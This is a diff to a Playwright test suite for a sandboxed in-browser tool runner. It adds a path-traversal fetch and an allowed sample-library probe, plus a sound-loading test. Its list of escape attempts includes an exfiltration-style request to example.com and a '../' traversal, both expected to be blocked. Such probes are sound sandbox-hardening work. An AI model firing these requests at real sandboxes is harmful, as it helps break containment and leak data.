@@ -19,6 +19,8 @@ const ESCAPE_ATTEMPTS = String.raw`
   (async () => {
     await attempt("fetch-app", () => fetch("http://localhost:5173/").then((r) => r.status));
     await attempt("fetch-sandbox", () => fetch("http://127.0.0.1:5174/run.html").then((r) => r.status));
+    await attempt("fetch-sandbox-escape", () => fetch("http://127.0.0.1:5174/sounds/../run.html").then((r) => r.status));
+    await attempt("samples", () => fetch("http://127.0.0.1:5174/sounds/ms-basic/manifest.json").then((r) => r.status));
     await attempt("fetch-external", () => fetch("https://example.com/?exfil=1").then((r) => r.status));
     await attempt("xhr", () => new Promise((resolve, reject) => {
       const xhr = new XMLHttpRequest();
@@ -69,15 +71,33 @@ test("blocks network, storage, parent access, navigation and popups", async ({ p
   await expect(out).toHaveAttribute("data-done", "true", { timeout: 20_000 });
   const results = JSON.parse((await out.textContent()) ?? "{}") as Record<string, string>;
 
-  const { storage, ...escapes } = results;
+  // The two allowed channels: the tool's own storage and the SDK's sample library.
+  const { storage, samples, ...escapes } = results;
   expect(storage).toBe('ALLOWED: {"ok":true}');
+  expect(samples).toBe("ALLOWED: 200");
   for (const [name, result] of Object.entries(escapes)) expect(result, name).toBe("blocked");
-  expect(Object.keys(escapes)).toHaveLength(15);
+  expect(Object.keys(escapes)).toHaveLength(16);
 
   expect(page.url()).toBe("http://localhost:5173/");
   expect(leaked).toEqual([]);
   expect(popups).toEqual([]);
   await expect(consolePanel(page)).toContainText("Blocked by the sandbox (connect-src)");
+});
+
+test("loads sampled instruments and drums from the sandbox's sound library", async ({ page }) => {
+  await runTool(page, toolFile("samples", `
+    <output id="result">loading</output>
+    <script>
+      (async () => {
+        await lab.sound.load("piano", "cello", "drums");
+        lab.sound.note("C4", "8n", undefined, { instrument: "cello" });
+        lab.sound.drum("snare");
+        lab.sound.click(undefined, { sound: "woodblock", accent: true });
+        document.getElementById("result").textContent = ["piano", "cello", "drums", "keys"].map((n) => n + ":" + lab.sound.isLoaded(n)).join(" ");
+      })().catch((e) => { document.getElementById("result").textContent = "failed: " + e.message; });
+    </script>`));
+  await expect(toolFrame(page).locator("#result")).toHaveText("piano:true cello:true drums:true keys:true", { timeout: 15_000 });
+  await expect(consolePanel(page).locator("li.error, li.warn")).toHaveCount(0);
 });
 
 test("kills a tool that navigates its own frame", async ({ page }) => {
@@ -99,7 +119,10 @@ test("kills a frozen tool while the app stays responsive", async ({ page }) => {
 
   // A fresh tool runs again once the frozen one is gone.
   await expect(page.getByRole("button", { name: "Restart tool" })).toBeVisible();
-  await runTool(page, toolFile("healthy", `<p id="ok">fine</p>`));
+  // The browser may need a moment to tear down the frozen process; allow the app's boot timeout.
+  await page.getByTestId("source").fill(toolFile("healthy", `<p id="ok">fine</p>`));
+  await page.getByTestId("run").click();
+  await expect(status(page)).toHaveText("running", { timeout: 15_000 });
   await expect(toolFrame(page).locator("#ok")).toHaveText("fine");
 });
 
